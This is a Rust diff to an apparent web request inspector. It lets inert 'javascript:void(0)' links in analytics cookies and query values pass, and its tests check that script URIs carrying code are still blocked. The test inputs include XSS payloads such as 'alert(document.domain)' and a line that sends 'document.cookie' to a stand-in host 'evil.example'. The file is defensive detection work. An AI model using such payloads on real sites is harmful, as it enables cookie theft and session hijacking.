@@ -603,6 +603,11 @@ impl Inspector {
                 if name == "shell_chain" && is_table_row(v) {
                     continue;
                 }
+                // `javascript:void(0)`, the link of countless buttons that analytics record
+                // as the clicked link: a script URI that runs nothing calls nothing
+                if name == "js_uri_call" && inert_script_uris(v) {
+                    continue;
+                }
                 add(class, name, w);
                 // a header never holds shell command substitution legitimately
                 // (Shellshock-era payloads in User-Agent, Referer, X-Forwarded-For)
@@ -1465,6 +1470,93 @@ fn is_table_row(v: &str) -> bool {
         && !t.contains([';', '&', '`', '$', '\n'])
 }
 
+/// Whether every script URI in `v` (decoded, lower-cased) whose script starts with a name
+/// is `javascript:void` of a number (`void(0)`, `void 0`) that nothing extends into more
+/// code. A browser runs a `javascript:` URI's whole text as one script, and these leave it
+/// inert:
+/// - the end of the value, or `;` (the statement ends);
+/// - `&name=`, the next parameter of a value that holds parameters (an analytics cookie
+///   recording the clicked link): as script, `void(0)&name=…` assigns to an expression,
+///   a syntax error, so nothing runs whatever follows;
+/// - a bracket that nothing opened (`void(0);}&…`): a syntax error as well;
+/// - a quote right after `void(0)` (the end of an HTML attribute): a string after an
+///   expression is a syntax error too.
+///
+/// Anything else is code: `void(0);alert(1)`, `void(alert(1))`, `void(0)&alert(1)`,
+/// `void(0)||x()`, a line break, comment or `,` before more script, and every
+/// `vbscript:` call.
+fn inert_script_uris(v: &str) -> bool {
+    let mut inert = false;
+    for (i, _) in v.match_indices("script") {
+        let vb = v[..i].ends_with("vb");
+        if !vb && !v[..i].ends_with("java") {
+            continue;
+        }
+        let Some(script) = v[i + "script".len()..].trim_start().strip_prefix(':') else {
+            continue;
+        };
+        let script = script.trim_start();
+        // a script that doesn't start with a name (`javascript:;`) calls nothing here
+        let named = script
+            .chars()
+            .next()
+            .is_some_and(|c| c.is_alphanumeric() || !c.is_ascii() || "_.[]$".contains(c));
+        if !named {
+            continue;
+        }
+        if vb || !void_literal_then_nothing(script) {
+            return false;
+        }
+        inert = true;
+    }
+    inert
+}
+
+/// `void(0)`, `void 0` (any number) followed by what can't make it run code (see
+/// [`inert_script_uris`]).
+fn void_literal_then_nothing(script: &str) -> bool {
+    let digits = |s: &str| s.len() - s.trim_start_matches(|c: char| c.is_ascii_digit()).len();
+    let Some(r) = script.strip_prefix("void") else {
+        return false;
+    };
+    let rest = if let Some(inner) = r.trim_start().strip_prefix('(') {
+        let inner = inner.trim_start();
+        let n = digits(inner);
+        match inner[n..].trim_start().strip_prefix(')') {
+            Some(rest) if n > 0 => rest,
+            _ => return false,
+        }
+    } else if r.starts_with(char::is_whitespace) {
+        let operand = r.trim_start();
+        match digits(operand) {
+            0 => return false,
+            n => &operand[n..],
+        }
+    } else {
+        return false;
+    };
+    if rest.starts_with(['"', '\'']) {
+        return true;
+    }
+    let mut rest = rest.trim_start();
+    while let Some(r) = rest.strip_prefix(';') {
+        rest = r.trim_start();
+    }
+    // the end, or a bracket that nothing opened (`void(0);}`): a syntax error
+    if rest.is_empty() || rest.starts_with([')', ']', '}']) {
+        return true;
+    }
+    // `&name=` (not `==`, not `=>`): an assignment to `void(0)&name`
+    let Some(param) = rest.strip_prefix('&') else {
+        return false;
+    };
+    let name = param.len()
+        - param
+            .trim_start_matches(|c: char| c.is_ascii_alphanumeric() || "_$.-[]".contains(c))
+            .len();
+    name > 0 && param[name..].starts_with('=') && !param[name + 1..].starts_with(['=', '>'])
+}
+
 fn floor_char(s: &str, mut i: usize) -> usize {
     while !s.is_char_boundary(i) {
         i -= 1;
@@ -1899,6 +1991,59 @@ mod tests {
             w.inspect_value("path", "/javascript-manual/document.cookie", false)
                 .is_none_or(|f| f.score < 7.0)
         );
+    }
+
+    /// `javascript:void(0)` runs nothing: analytics record it as the clicked link (an
+    /// Adobe-style click-map cookie, a tracked link URL). Any script beyond it still blocks.
+    #[test]
+    fn inert_script_uris_pass_and_script_after_them_blocks() {
+        let w = Inspector::new();
+        let score =
+            |location: &str, v: &str| w.inspect_value(location, v, true).map_or(0.0, |f| f.score);
+        // made-up values of the recorded shapes: the click-map cookie nests its link in
+        // encoded parameters, the tracker sends the link as a query value
+        let click_map = "shop%3D%2526c.%2526a.%2526activitymap.%2526page%253Dhome%2526link%253DMenu%2526region%253Dnav%2526.activitymap%2526.a%2526.c%2526pid%253Dhome%2526oid%253Djavascript%25253Avoid(0)%25253B%2526oidt%253D2%2526ot%253DA";
+        for (location, v) in [
+            ("cookie:s_x", click_map),
+            ("cookie:s_x", &click_map.replace("%25253B", "")),
+            (
+                "cookie:s_x",
+                &click_map.replace("%25253B", "%25253B%25257D"),
+            ),
+            ("query:link_url", "javascript:void(0)"),
+            ("query:link_url", "javascript:void(0);"),
+            ("query:link_url", "javascript: void 0"),
+            ("query:link_url", "JavaScript:Void(0)"),
+            ("query:dest", "javascript:void(0)&ot=A&pe=lnk_o"),
+            ("query:link_url", "javascript:;"),
+        ] {
+            assert!(score(location, v) < 7.0, "{location}: {v}");
+        }
+        // the end of an HTML attribute right after `void(0)`
+        assert!(inert_script_uris("<a href=\"javascript:void(0)\">"));
+        assert!(inert_script_uris("<a href='javascript:void(0)'>"));
+        assert!(!inert_script_uris("javascript:void(0);'<b>'"));
+        assert!(!inert_script_uris("javascript:void(0) 'x'"));
+        assert!(!inert_script_uris("javascript:void(0)&x=>alert(1)"));
+        for v in [
+            "javascript:void(0);alert(1)",
+            "javascript:void(alert(1))",
+            "javascript:void(0)&alert(1)",
+            "javascript:void(0)||alert(document.domain)",
+            "javascript:void(0),alert(1)",
+            "javascript:void(0)%0aalert(1)",
+            "javascript:void(0)/**/;alert(1)",
+            "javascript:void(0)&x==alert(1)",
+            "javascript:void(0);(alert(1))",
+            "javascript:void(0);[alert(1)]",
+            "javascript:void 0;fetch('//evil.example/'+document.cookie)",
+            "javascript:alert(1)",
+            "pid=home&oid=javascript:void(0)&ot=A&u=javascript:alert(1)",
+            "vbscript:msgbox(1)",
+        ] {
+            assert!(score("query:link_url", v) >= 7.0, "{v}");
+            assert!(score("cookie:s_x", v) >= 7.0, "{v}");
+        }
     }
 
     #[test]
